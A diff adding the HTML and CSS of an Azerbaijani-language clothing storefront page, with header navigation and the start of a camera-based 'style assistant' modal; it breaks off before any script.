@@ -1,0 +1,2233 @@
+<!doctype html>
+<html lang="az">
+
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Shopping — Minimalist Geyim & Aksesuarlar</title>
+    <link rel="stylesheet"
+        href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,300;9..144,400;9..144,500&family=Manrope:wght@400;500;600;700&display=swap">
+    <style>
+        /* 1. Dəyişənlər və mövzu */
+        :root {
+            --bg: #f6f1e9;
+            --ink: #1f1c18;
+            --mut: #6f685e;
+            --ln: #ddd4c4;
+            --sf: #ece4d6;
+            --ac: #1f1c18;
+            --act: #f6f1e9;
+            --hl: #a2552f;
+            --err: #b3261e;
+            --ff: Fraunces, Georgia, serif;
+            box-sizing: border-box
+        }
+
+        @media(prefers-color-scheme:dark) {
+            :root:not([data-theme=light]) {
+                --bg: #14120f;
+                --ink: #efe9de;
+                --mut: #a69e90;
+                --ln: #342f28;
+                --sf: #1e1b17;
+                --ac: #efe9de;
+                --act: #14120f;
+                --hl: #d98c62;
+                --err: #ff8a80
+            }
+        }
+
+        :root[data-theme=dark] {
+            --bg: #14120f;
+            --ink: #efe9de;
+            --mut: #a69e90;
+            --ln: #342f28;
+            --sf: #1e1b17;
+            --ac: #efe9de;
+            --act: #14120f;
+            --hl: #d98c62;
+            --err: #ff8a80
+        }
+
+        *,
+        *::before,
+        *::after {
+            box-sizing: inherit
+        }
+
+        body {
+            margin: 0;
+            font: 400 15px/1.6 Manrope, system-ui, Arial, sans-serif;
+            background: var(--bg);
+            color: var(--ink);
+            padding-bottom: calc(64px + env(safe-area-inset-bottom, 0px));
+            overflow-x: hidden
+        }
+
+        a {
+            color: inherit;
+            text-decoration: none
+        }
+
+        button,
+        select,
+        input {
+            font: inherit;
+            color: inherit
+        }
+
+        button {
+            cursor: pointer
+        }
+
+        h1,
+        h2,
+        h3 {
+            font-family: var(--ff);
+            font-weight: 400;
+            line-height: 1.1;
+            letter-spacing: -.015em;
+            margin: 0
+        }
+
+        p {
+            margin: 0 0 10px
+        }
+
+        svg {
+            display: block
+        }
+
+        :focus-visible {
+            outline: 2px solid var(--hl);
+            outline-offset: 3px
+        }
+
+        .vh {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            overflow: hidden;
+            clip: rect(0 0 0 0)
+        }
+
+        .skip {
+            position: absolute;
+            left: 8px;
+            top: -60px;
+            background: var(--ac);
+            color: var(--act);
+            padding: 10px 14px;
+            z-index: 90
+        }
+
+        .skip:focus {
+            top: 8px
+        }
+
+        .w {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 0 20px
+        }
+
+        .nar {
+            max-width: 640px
+        }
+
+        .mut,
+        .note {
+            color: var(--mut);
+            font-size: .9rem
+        }
+
+        .er {
+            color: var(--err);
+            font-size: .85rem;
+            display: block;
+            margin-top: 4px
+        }
+
+        .er:empty {
+            display: none
+        }
+
+        .eyebrow {
+            font-size: .72rem;
+            letter-spacing: .2em;
+            text-transform: uppercase;
+            color: var(--mut);
+            font-weight: 600
+        }
+
+        /* 2. Düymələr və formalar */
+        .b {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            min-height: 48px;
+            padding: 0 28px;
+            border: 1px solid var(--ac);
+            background: var(--ac);
+            color: var(--act);
+            font-weight: 600;
+            letter-spacing: .04em;
+            font-size: .85rem;
+            text-transform: uppercase;
+            transition: .25s
+        }
+
+        .b:hover {
+            background: var(--hl);
+            border-color: var(--hl);
+            color: #fff
+        }
+
+        .b.o {
+            background: none;
+            color: var(--ink)
+        }
+
+        .b.o:hover {
+            background: var(--ac);
+            border-color: var(--ac);
+            color: var(--act)
+        }
+
+        .b[disabled] {
+            opacity: .45;
+            cursor: not-allowed;
+            pointer-events: none
+        }
+
+        .b.f {
+            width: 100%
+        }
+
+        .ul {
+            background: none;
+            border: 0;
+            padding: 0;
+            min-height: 44px;
+            display: inline-flex;
+            align-items: center;
+            font-weight: 600;
+            font-size: .88rem;
+            border-bottom: 1px solid currentColor;
+            border-radius: 0;
+            height: fit-content;
+            align-self: center
+        }
+
+        .ul:hover {
+            color: var(--hl)
+        }
+
+        .fl {
+            margin-bottom: 16px
+        }
+
+        .fl label {
+            display: block;
+            font-size: .8rem;
+            font-weight: 600;
+            margin-bottom: 6px
+        }
+
+        .fl input[type=text],
+        .fl input[type=email],
+        .fl input[type=tel],
+        .fl input[type=password],
+        .fl input:not([type]) {
+            width: 100%;
+            min-height: 48px;
+            padding: 0 14px;
+            border: 1px solid var(--ln);
+            background: var(--sf);
+            border-radius: 0
+        }
+
+        .fl input:focus {
+            border-color: var(--ink);
+            outline: 0
+        }
+
+        .fl input[aria-invalid=true] {
+            border-color: var(--err)
+        }
+
+        .pw {
+            position: relative
+        }
+
+        .pw button {
+            position: absolute;
+            right: 6px;
+            top: 6px;
+            height: 36px;
+            border: 0;
+            background: none;
+            font-size: .8rem;
+            font-weight: 600;
+            text-decoration: underline
+        }
+
+        .radio {
+            display: flex;
+            gap: 12px;
+            align-items: flex-start;
+            padding: 16px;
+            border: 1px solid var(--ln);
+            margin-bottom: 10px;
+            cursor: pointer
+        }
+
+        .radio:has(input:checked) {
+            border-color: var(--ink);
+            background: var(--sf)
+        }
+
+        .radio small {
+            display: block;
+            color: var(--mut)
+        }
+
+        /* 3. Header və naviqasiya */
+        .ann {
+            background: var(--ac);
+            color: var(--act);
+            text-align: center;
+            font-size: .76rem;
+            letter-spacing: .08em;
+            padding: 8px 12px
+        }
+
+        .hd {
+            position: sticky;
+            top: 0;
+            z-index: 40;
+            background: color-mix(in srgb, var(--bg) 92%, transparent);
+            backdrop-filter: blur(10px);
+            border-bottom: 1px solid var(--ln)
+        }
+
+        .hr {
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            min-height: 68px
+        }
+
+        .logo {
+            font-family: var(--ff);
+            font-size: 1.7rem;
+            letter-spacing: .3em;
+            padding-left: .3em
+        }
+
+        .dn {
+            display: none;
+            gap: 28px;
+            margin-left: 24px;
+            font-size: .88rem;
+            font-weight: 500
+        }
+
+        .dn a {
+            padding: 8px 0;
+            border-bottom: 1px solid transparent
+        }
+
+        .dn a:hover,
+        .dn a[aria-current] {
+            border-color: var(--ink)
+        }
+
+        .sp {
+            flex: 1
+        }
+
+        .sf {
+            display: none;
+            align-items: center;
+            border-bottom: 1px solid var(--ln);
+            width: 220px
+        }
+
+        .sf input {
+            flex: 1;
+            min-width: 0;
+            border: 0;
+            background: none;
+            height: 40px;
+            outline: 0
+        }
+
+        .ac {
+            display: flex;
+            align-items: center;
+            gap: 2px
+        }
+
+        .ib {
+            position: relative;
+            width: 44px;
+            height: 44px;
+            display: inline-grid;
+            place-items: center;
+            background: none;
+            border: 0;
+            border-radius: 50%
+        }
+
+        .ib:hover {
+            background: var(--sf)
+        }
+
+        .cn {
+            position: absolute;
+            top: 4px;
+            right: 2px;
+            min-width: 17px;
+            height: 17px;
+            padding: 0 4px;
+            border-radius: 9px;
+            background: var(--hl);
+            color: #fff;
+            font-size: .66rem;
+            font-weight: 700;
+            display: grid;
+            place-items: center
+        }
+
+        .cn:empty {
+            display: none
+        }
+
+        .sm-s {
+            display: none;
+            border-top: 1px solid var(--ln);
+            padding: 8px 0
+        }
+
+        body.so .sm-s {
+            display: block
+        }
+
+        .sm-s form {
+            display: flex;
+            border: 1px solid var(--ln)
+        }
+
+        .sm-s input {
+            flex: 1;
+            height: 44px;
+            border: 0;
+            background: none;
+            padding: 0 12px;
+            outline: 0
+        }
+
+        .bn {
+            position: fixed;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            z-index: 40;
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            background: var(--bg);
+            border-top: 1px solid var(--ln);
+            padding-bottom: env(safe-area-inset-bottom, 0px)
+        }
+
+        .bn a {
+            display: grid;
+            place-items: center;
+            min-height: 56px;
+            font-size: .72rem;
+            font-weight: 600;
+            color: var(--mut)
+        }
+
+        .bn a[aria-current] {
+            color: var(--ink);
+            box-shadow: inset 0 2px var(--hl)
+        }
+
+        @media(min-width:900px) {
+            .dn {
+                display: flex
+            }
+
+            .sf {
+                display: flex
+            }
+
+            .sbt {
+                display: none
+            }
+
+            .bn {
+                display: none
+            }
+
+            body {
+                padding-bottom: 0
+            }
+        }
+
+        /* 4. Bölmələr, başlıqlar, kartlar */
+        .sec {
+            padding: 64px 0 0
+        }
+
+        .sh {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            gap: 16px;
+            margin-bottom: 28px
+        }
+
+        .sh h2 {
+            font-size: clamp(1.7rem, 3.4vw, 2.5rem)
+        }
+
+        .ph {
+            padding: 44px 0 24px
+        }
+
+        .ph h1 {
+            font-size: clamp(2.2rem, 5vw, 3.6rem)
+        }
+
+        .g {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 28px 14px
+        }
+
+        @media(min-width:760px) {
+            .g {
+                grid-template-columns: repeat(3, 1fr);
+                gap: 36px 20px
+            }
+        }
+
+        @media(min-width:1100px) {
+            .g {
+                grid-template-columns: repeat(4, 1fr)
+            }
+        }
+
+        .cd {
+            position: relative
+        }
+
+        .im {
+            display: block;
+            overflow: hidden;
+            background: var(--sf);
+            aspect-ratio: 4/5;
+            position: relative
+        }
+
+        .im img,
+        .gm img,
+        .gt img {
+            position: absolute;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transition: transform .7s cubic-bezier(.2, .7, .2, 1)
+        }
+
+        .cd:hover .im img,
+        .tl:hover .im img {
+            transform: scale(1.06)
+        }
+
+        .qa {
+            position: absolute;
+            left: 10px;
+            right: 10px;
+            bottom: 10px;
+            opacity: 0;
+            pointer-events: none;
+            transition: .3s;
+            background: color-mix(in srgb, var(--bg) 95%, transparent);
+            backdrop-filter: blur(4px);
+            text-align: center;
+            padding: 12px;
+            font-size: .78rem;
+            font-weight: 600;
+            letter-spacing: .1em;
+            text-transform: uppercase;
+            z-index: 3;
+            border: 1px solid var(--ln)
+        }
+
+        @media(hover:hover) {
+            .cd:hover .qa {
+                opacity: 1;
+                pointer-events: auto
+            }
+        }
+
+        .cd h3 {
+            font: 500 .95rem/1.3 Manrope, sans-serif;
+            letter-spacing: 0;
+            margin-top: 14px
+        }
+
+        .pr {
+            font-weight: 600;
+            margin: 2px 0 8px
+        }
+
+        .dt {
+            display: inline-block;
+            width: 13px;
+            height: 13px;
+            border-radius: 50%;
+            border: 1px solid color-mix(in srgb, var(--ink) 25%, transparent);
+            margin-right: 3px;
+            vertical-align: middle
+        }
+
+        .dt.big {
+            width: 26px;
+            height: 26px;
+            margin: 0
+        }
+
+        .tag {
+            position: absolute;
+            left: 10px;
+            top: 10px;
+            background: var(--bg);
+            font-size: .66rem;
+            letter-spacing: .14em;
+            text-transform: uppercase;
+            font-weight: 700;
+            padding: 5px 9px;
+            z-index: 2;
+            border: 1px solid var(--ln)
+        }
+
+        .fv {
+            position: absolute;
+            right: 6px;
+            top: 6px;
+            z-index: 2;
+            width: 44px;
+            height: 44px;
+            border: 0;
+            background: none;
+            display: grid;
+            place-items: center;
+            border-radius: 50%;
+            color: #2a2620;
+            transition: .2s
+        }
+
+        .fv:hover {
+            background: rgba(255, 255, 255, .6)
+        }
+
+        .fv[aria-pressed=true] {
+            color: var(--hl)
+        }
+
+        .cd.sold .im img {
+            opacity: .55;
+            filter: grayscale(.6)
+        }
+
+        .tl {
+            position: relative;
+            display: block
+        }
+
+        .tl span {
+            position: absolute;
+            left: 14px;
+            bottom: 14px;
+            background: var(--bg);
+            padding: 8px 16px;
+            font-size: .8rem;
+            font-weight: 600;
+            letter-spacing: .12em;
+            text-transform: uppercase;
+            z-index: 2;
+            border: 1px solid var(--ln)
+        }
+
+        /* 5. Ana səhifə & Promo & Testimonials */
+        .hero {
+            display: grid;
+            gap: 28px;
+            padding: 36px 0 0;
+            align-items: center
+        }
+
+        .hero h1 {
+            font-size: clamp(2.8rem, 8vw, 6rem);
+            font-weight: 300;
+            margin: 14px 0 20px
+        }
+
+        .hero h1 em {
+            font-style: italic;
+            color: var(--hl)
+        }
+
+        .hero p.lead {
+            max-width: 440px;
+            color: var(--mut);
+            font-size: 1.05rem
+        }
+
+        .hero .hp {
+            background: var(--sf);
+            aspect-ratio: 6/5.6;
+            overflow: hidden;
+            position: relative
+        }
+
+        .hero .hp img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover
+        }
+
+        @media(min-width:900px) {
+            .hero {
+                grid-template-columns: 1fr 1.1fr;
+                gap: 60px;
+                padding-top: 56px
+            }
+        }
+
+        .vals {
+            display: grid;
+            gap: 1px;
+            background: var(--ln);
+            border: 1px solid var(--ln);
+            margin-top: 56px
+        }
+
+        .vals div {
+            background: var(--bg);
+            padding: 20px;
+            font-size: .88rem
+        }
+
+        .vals b {
+            display: block;
+            font-family: var(--ff);
+            font-weight: 400;
+            font-size: 1.1rem
+        }
+
+        @media(min-width:760px) {
+            .vals {
+                grid-template-columns: repeat(3, 1fr)
+            }
+        }
+
+        .cats {
+            display: grid;
+            gap: 14px;
+            grid-template-columns: repeat(2, 1fr)
+        }
+
+        .cats .im {
+            aspect-ratio: 1
+        }
+
+        @media(min-width:900px) {
+            .cats {
+                grid-template-columns: repeat(4, 1fr)
+            }
+        }
+
+        .sea {
+            margin-top: 72px;
+            padding: 56px 0 64px;
+            background: var(--sf)
+        }
+
+        .sea p {
+            color: var(--mut);
+            max-width: 520px;
+            margin: 10px 0 0
+        }
+
+        .promo-banner {
+            margin-top: 64px;
+            background: var(--ac);
+            color: var(--act);
+            padding: 48px 24px;
+            display: grid;
+            gap: 24px;
+            align-items: center;
+            text-align: center
+        }
+
+        .promo-banner h2 {
+            font-size: clamp(1.8rem, 4vw, 2.8rem);
+            color: var(--act)
+        }
+
+        .promo-timer {
+            display: flex;
+            justify-content: center;
+            gap: 16px;
+            font-family: var(--ff)
+        }
+
+        .timer-box {
+            background: color-mix(in srgb, var(--bg) 15%, transparent);
+            padding: 12px 18px;
+            min-width: 70px;
+            border: 1px solid color-mix(in srgb, var(--act) 20%, transparent)
+        }
+
+        .timer-box span {
+            display: block;
+            font-size: 1.6rem;
+            line-height: 1
+        }
+
+        .timer-box small {
+            font-family: Manrope, sans-serif;
+            font-size: .65rem;
+            letter-spacing: .1em;
+            text-transform: uppercase;
+            color: var(--mut)
+        }
+
+        @media(min-width:760px) {
+            .promo-banner {
+                grid-template-columns: 1fr auto;
+                text-align: left
+            }
+        }
+
+        .reviews {
+            display: grid;
+            gap: 20px;
+            grid-template-columns: 1fr
+        }
+
+        @media(min-width:760px) {
+            .reviews {
+                grid-template-columns: repeat(3, 1fr)
+            }
+        }
+
+        .rev-card {
+            background: var(--bg);
+            border: 1px solid var(--ln);
+            padding: 24px
+        }
+
+        .rev-card .stars {
+            color: var(--hl);
+            margin-bottom: 8px
+        }
+
+        .news-box {
+            background: var(--sf);
+            border: 1px solid var(--ln);
+            padding: 48px 24px;
+            text-align: center;
+            margin-top: 72px
+        }
+
+        .news-box form {
+            display: flex;
+            gap: 8px;
+            max-width: 480px;
+            margin: 20px auto 0;
+            flex-wrap: wrap
+        }
+
+        .news-box input {
+            flex: 1;
+            min-width: 220px;
+            min-height: 48px;
+            padding: 0 16px;
+            border: 1px solid var(--ln);
+            background: var(--bg)
+        }
+
+        footer {
+            margin-top: 80px;
+            border-top: 1px solid var(--ln);
+            padding: 40px 0;
+            color: var(--mut);
+            font-size: .85rem
+        }
+
+        footer .w {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 16px 40px;
+            justify-content: space-between;
+            align-items: center
+        }
+
+        footer .logo {
+            color: var(--ink);
+            font-size: 1.3rem
+        }
+
+        /* 6. Kataloq, filtr çekmecesi */
+        .tb {
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            gap: 12px 16px;
+            padding: 14px 0;
+            border-block: 1px solid var(--ln);
+            margin-bottom: 16px
+        }
+
+        .tb .b {
+            min-height: 42px;
+            padding: 0 20px
+        }
+
+        .tb [role=status] {
+            flex: 1;
+            color: var(--mut);
+            font-size: .88rem
+        }
+
+        select {
+            min-height: 42px;
+            padding: 0 12px;
+            border: 1px solid var(--ln);
+            background: var(--bg);
+            border-radius: 0
+        }
+
+        .ch {
+            display: inline-flex;
+            gap: 8px;
+            align-items: center;
+            min-height: 36px;
+            padding: 0 12px;
+            margin: 0 8px 8px 0;
+            border: 1px solid var(--ln);
+            background: var(--sf);
+            border-radius: 999px;
+            font-size: .82rem
+        }
+
+        .ch:hover {
+            border-color: var(--ink)
+        }
+
+        .ov {
+            position: fixed;
+            inset: 0;
+            background: rgba(20, 16, 10, .5);
+            opacity: 0;
+            pointer-events: none;
+            transition: .3s;
+            z-index: 70
+        }
+
+        .ov.on {
+            opacity: 1;
+            pointer-events: auto
+        }
+
+        .fp {
+            position: fixed;
+            top: 0;
+            right: 0;
+            bottom: 0;
+            width: min(400px, 92vw);
+            background: var(--bg);
+            z-index: 80;
+            transform: translateX(100%);
+            transition: transform .35s cubic-bezier(.2, .7, .2, 1);
+            padding: 24px 24px calc(24px + env(safe-area-inset-bottom, 0px));
+            overflow-y: auto;
+            overscroll-behavior: contain
+        }
+
+        .fp.on {
+            transform: none
+        }
+
+        .fp fieldset {
+            border: 0;
+            border-top: 1px solid var(--ln);
+            padding: 16px 0;
+            margin: 0
+        }
+
+        .fp legend {
+            font-size: .72rem;
+            letter-spacing: .16em;
+            text-transform: uppercase;
+            font-weight: 700;
+            padding: 0 8px 0 0;
+            float: left;
+            width: 100%;
+            margin-bottom: 12px
+        }
+
+        .fr {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 8px;
+            clear: both
+        }
+
+        .op {
+            min-height: 44px;
+            min-width: 44px;
+            padding: 0 16px;
+            border: 1px solid var(--ln);
+            background: none;
+            font-weight: 500;
+            transition: .2s
+        }
+
+        .op:hover {
+            border-color: var(--ink)
+        }
+
+        .op[aria-pressed=true] {
+            background: var(--ac);
+            color: var(--act);
+            border-color: var(--ac)
+        }
+
+        .op.x {
+            color: var(--mut);
+            text-decoration: line-through;
+            background: repeating-linear-gradient(135deg, transparent 0 6px, var(--ln) 6px 7px)
+        }
+
+        .sw {
+            width: 44px;
+            height: 44px;
+            display: grid;
+            place-items: center;
+            border: 1px solid transparent;
+            border-radius: 50%;
+            background: none
+        }
+
+        .sw[aria-pressed=true] {
+            border-color: var(--ink)
+        }
+
+        body.fo-open {
+            overflow: hidden
+        }
+
+        /* 7. Məhsul detalı */
+        .pp {
+            display: grid;
+            gap: 32px;
+            margin-bottom: 56px
+        }
+
+        @media(min-width:900px) {
+            .pp {
+                grid-template-columns: 1.15fr 1fr;
+                gap: 64px
+            }
+
+            .gal {
+                position: sticky;
+                top: 96px;
+                align-self: start
+            }
+        }
+
+        .gm {
+            background: var(--sf);
+            aspect-ratio: 4/5;
+            overflow: hidden;
+            position: relative
+        }
+
+        .gt {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+            margin-top: 10px
+        }
+
+        .gt button {
+            padding: 0;
+            border: 1px solid transparent;
+            background: var(--sf);
+            aspect-ratio: 4/5;
+            overflow: hidden;
+            position: relative
+        }
+
+        .gt button[aria-pressed=true] {
+            border-color: var(--ink)
+        }
+
+        .pi h1 {
+            font-size: clamp(2rem, 4vw, 3rem);
+            margin: 8px 0 10px
+        }
+
+        .pi h2 {
+            font: 700 .72rem Manrope, sans-serif;
+            letter-spacing: .16em;
+            text-transform: uppercase;
+            margin: 24px 0 10px
+        }
+
+        .bigp {
+            font-size: 1.5rem;
+            font-family: var(--ff);
+            margin-bottom: 14px
+        }
+
+        .vscan-box {
+            margin: 16px 0 20px;
+            padding: 18px 20px;
+            border: 1px solid var(--ln);
+            background: var(--sf);
+            display: flex;
+            flex-direction: column;
+            gap: 12px
+        }
+
+        .vscan-box .vscan-top {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px
+        }
+
+        .vscan-badge {
+            font-size: .68rem;
+            letter-spacing: .14em;
+            text-transform: uppercase;
+            color: var(--hl);
+            font-weight: 700
+        }
+
+        .vscan-box p {
+            font-size: .88rem;
+            color: var(--mut);
+            margin: 0
+        }
+
+        .vscan-modal-ov {
+            position: fixed;
+            inset: 0;
+            background: rgba(14, 12, 9, .65);
+            backdrop-filter: blur(4px);
+            z-index: 95;
+            display: none;
+            align-items: center;
+            justify-content: center;
+            padding: 20px
+        }
+
+        .vscan-modal-ov.on {
+            display: flex
+        }
+
+        .vscan-modal {
+            width: min(460px, 100%);
+            background: var(--bg);
+            border: 1px solid var(--ln);
+            padding: 28px;
+            box-shadow: 0 24px 60px rgba(0, 0, 0, .28)
+        }
+
+        .vscan-meta {
+            margin-top: 14px;
+            padding-top: 14px;
+            border-top: 1px solid var(--ln);
+            font-size: .8rem;
+            color: var(--mut);
+            display: flex;
+            justify-content: space-between;
+            gap: 12px
+        }
+
+        details {
+            border-top: 1px solid var(--ln);
+            padding: 14px 0
+        }
+
+        details:last-of-type {
+            border-bottom: 1px solid var(--ln)
+        }
+
+        summary {
+            cursor: pointer;
+            font-weight: 600;
+            list-style: none;
+            display: flex;
+            justify-content: space-between
+        }
+
+        summary::after {
+            content: "+";
+            font-weight: 400
+        }
+
+        details[open] summary::after {
+            content: "−"
+        }
+
+        details p,
+        details table {
+            margin-top: 10px
+        }
+
+        table {
+            border-collapse: collapse;
+            width: 100%;
+            font-size: .85rem
+        }
+
+        th,
+        td {
+            text-align: left;
+            padding: 6px 8px;
+            border-bottom: 1px solid var(--ln)
+        }
+
+        .stk {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: .88rem;
+            margin: 16px 0 4px
+        }
+
+        .stk i {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #4f8a4b
+        }
+
+        .stk.low i {
+            background: #d19a28
+        }
+
+        .stk.no i {
+            background: var(--err)
+        }
+
+        /* 8. Səbət, checkout, hesab */
+        .cl {
+            display: grid;
+            gap: 40px;
+            padding-bottom: 20px
+        }
+
+        @media(min-width:900px) {
+            .cl {
+                grid-template-columns: 1.6fr 1fr;
+                align-items: start
+            }
+        }
+
+        .ln {
+            display: grid;
+            grid-template-columns: 92px 1fr auto;
+            gap: 16px;
+            padding: 20px 0;
+            border-bottom: 1px solid var(--ln)
+        }
+
+        .ln .im {
+            aspect-ratio: 4/5
+        }
+
+        .ln h3 {
+            font: 600 .95rem Manrope, sans-serif;
+            letter-spacing: 0
+        }
+
+        .qt {
+            display: inline-flex;
+            align-items: center;
+            border: 1px solid var(--ln);
+            margin: 10px 14px 0 0
+        }
+
+        .qt button {
+            width: 40px;
+            height: 40px;
+            border: 0;
+            background: none;
+            font-size: 1.1rem
+        }
+
+        .qt span {
+            min-width: 30px;
+            text-align: center
+        }
+
+        .sum {
+            background: var(--sf);
+            padding: 28px;
+            position: sticky;
+            top: 96px
+        }
+
+        .sum h2 {
+            font-size: 1.5rem;
+            margin-bottom: 16px
+        }
+
+        .r {
+            display: flex;
+            justify-content: space-between;
+            gap: 12px;
+            padding: 6px 0
+        }
+
+        .r.t {
+            border-top: 1px solid var(--ln);
+            margin-top: 8px;
+            padding-top: 14px;
+            font-weight: 700;
+            font-size: 1.1rem
+        }
+
+        .mini {
+            display: flex;
+            justify-content: space-between;
+            gap: 10px;
+            font-size: .85rem;
+            padding: 4px 0;
+            color: var(--mut)
+        }
+
+        .bar {
+            height: 4px;
+            background: var(--ln);
+            margin: 10px 0
+        }
+
+        .bar i {
+            display: block;
+            height: 100%;
+            background: var(--hl);
+            transition: width .4s
+        }
+
+        .st {
+            display: flex;
+            gap: 6px;
+            list-style: none;
+            padding: 0;
+            margin: 0 0 28px;
+            counter-reset: s
+        }
+
+        .st li {
+            flex: 1;
+            padding-top: 10px;
+            border-top: 2px solid var(--ln);
+            font-size: .8rem;
+            font-weight: 600;
+            color: var(--mut);
+            counter-increment: s
+        }
+
+        .st li::before {
+            content: counter(s) ". "
+        }
+
+        .st li.on {
+            border-color: var(--ink);
+            color: var(--ink)
+        }
+
+        .box {
+            background: var(--sf);
+            padding: 20px;
+            margin-bottom: 20px
+        }
+
+        .od {
+            border: 1px solid var(--ln);
+            padding: 16px;
+            margin-bottom: 12px
+        }
+
+        .tabs {
+            display: flex;
+            gap: 8px;
+            margin: 20px 0
+        }
+
+        .em {
+            text-align: center;
+            padding: 72px 0
+        }
+
+        .em h1 {
+            font-size: clamp(1.8rem, 4vw, 2.6rem);
+            margin-bottom: 12px
+        }
+
+        .em p {
+            color: var(--mut);
+            margin-bottom: 24px
+        }
+
+        #toast {
+            position: fixed;
+            left: 50%;
+            bottom: calc(76px + env(safe-area-inset-bottom, 0px));
+            transform: translate(-50%, 20px);
+            background: var(--ac);
+            color: var(--act);
+            padding: 12px 18px;
+            display: flex;
+            gap: 16px;
+            align-items: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: .3s;
+            z-index: 100;
+            max-width: 92vw;
+            font-size: .88rem;
+            border: 1px solid var(--ln)
+        }
+
+        #toast.on {
+            opacity: 1;
+            transform: translate(-50%, 0);
+            pointer-events: auto
+        }
+
+        #toast button {
+            background: none;
+            border: 0;
+            color: inherit;
+            text-decoration: underline;
+            font-weight: 700;
+            min-height: 36px
+        }
+
+        @media(min-width:900px) {
+            #toast {
+                bottom: 28px
+            }
+        }
+
+        @media(max-width:480px) {
+            .ln {
+                grid-template-columns: 72px 1fr
+            }
+
+            .ln>b {
+                grid-column: 2
+            }
+
+            .sum {
+                padding: 20px
+            }
+        }
+
+        @media(prefers-reduced-motion:reduce) {
+            * {
+                transition: none !important
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <a class="skip" href="#main" data-act="skip">Əsas məzmuna keç</a>
+    <div class="ann">100 ₼-dən yuxarı sifarişlərdə pulsuz çatdırılma · Bakı üzrə 1–2 iş günü</div>
+    <header class="hd">
+        <div class="w hr">
+            <a class="logo" href="#home" data-act="go" data-v="home" aria-label="NOVA, ana səhifə">Shopping</a>
+            <nav class="dn" aria-label="Əsas menyu">
+                <a href="#catalog" data-act="go" data-v="catalog" data-cat="w">Qadın</a>
+                <a href="#catalog" data-act="go" data-v="catalog" data-cat="m">Kişi</a>
+                <a href="#catalog" data-act="go" data-v="catalog" data-cat="a">Aksesuarlar</a>
+                <a href="#catalog" data-act="go" data-v="catalog" data-nw="1">Yeni gələnlər</a>
+            </nav>
+            <span class="sp"></span>
+            <form class="sf" data-form="search" role="search">
+                <label class="vh" for="q">Məhsul axtar</label>
+                <input id="q" name="q" type="search" placeholder="Axtar…" autocomplete="off">
+                <button class="ib" aria-label="Axtar"><svg width="20" height="20" viewBox="0 0 24 24" fill="none"
+                        stroke="currentColor" stroke-width="1.6">
+                        <circle cx="11" cy="11" r="6.5" />
+                        <path d="M16 16l5 5" />
+                    </svg></button>
+            </form>
+            <div class="ac">
+                <button class="ib sbt" data-act="tg" aria-label="Axtarışı aç"><svg width="21" height="21"
+                        viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <circle cx="11" cy="11" r="6.5" />
+                        <path d="M16 16l5 5" />
+                    </svg></button>
+                <button class="ib" data-act="theme" aria-label="Mövzunu dəyiş"><svg width="20" height="20"
+                        viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M20 14.5A8 8 0 019.5 4 8 8 0 1020 14.5z" />
+                    </svg></button>
+                <a class="ib" href="#fav" data-act="go" data-v="fav" aria-label="Favoritlər"><svg width="21" height="21"
+                        viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M12 20s-7-4.4-7-10a4 4 0 017-2.6A4 4 0 0119 10c0 5.6-7 10-7 10z" />
+                    </svg><span class="cn" id="fc"></span></a>
+                <a class="ib" href="#account" data-act="go" data-v="account" id="ua" aria-label="Hesab"><svg width="21"
+                        height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <circle cx="12" cy="8" r="4" />
+                        <path d="M4 21c0-4.5 3.5-7 8-7s8 2.5 8 7" />
+                    </svg></a>
+                <a class="ib" href="#cart" data-act="go" data-v="cart" aria-label="Səbət"><svg width="21" height="21"
+                        viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M5 8h14l-1 12H6zM9 8V6a3 3 0 016 0v2" />
+                    </svg><span class="cn" id="cc"></span></a>
+            </div>
+        </div>
+        <div class="sm-s">
+            <div class="w">
+                <form data-form="search" role="search"><label class="vh" for="q2">Məhsul axtar</label><input id="q2"
+                        name="q" type="search" placeholder="Məhsul axtar" autocomplete="off"><button class="ib"
+                        aria-label="Axtar"><svg width="20" height="20" viewBox="0 0 24 24" fill="none"
+                            stroke="currentColor" stroke-width="1.6">
+                            <circle cx="11" cy="11" r="6.5" />
+                            <path d="M16 16l5 5" />
+                        </svg></button></form>
+            </div>
+        </div>
+    </header>
+
+    <main id="main" tabindex="-1">
+        <div id="app"></div>
+    </main>
+
+    <!-- Stil və Ton Uyğunluğu Modalı -->
+    <div class="vscan-modal-ov" id="vscan-modal" role="dialog" aria-modal="true" aria-labelledby="vscan-title">
+        <div class="vscan-modal">
+            <span class="eyebrow">NOVA Stil Köməkçisi</span>
+            <h2 id="vscan-title" style="font-size:1.55rem;margin:8px 0 10px">Ton və model uyğunluğunu yoxla</h2>
+            <p class="mut">Bu modelin sizdəki gündəlik rəng və siluet uyğunluğunu dəqiqləşdirmək üçün stil analizi
+                kameradan istifadə edir. Uyğun tonlar saniyələr içində seçilir.</p>
+            <div class="vscan-meta">
+                <span>Dəqiqlik: 98%</span>
+                <span>Avtomatik rəng seçimi</span>
+            </div>
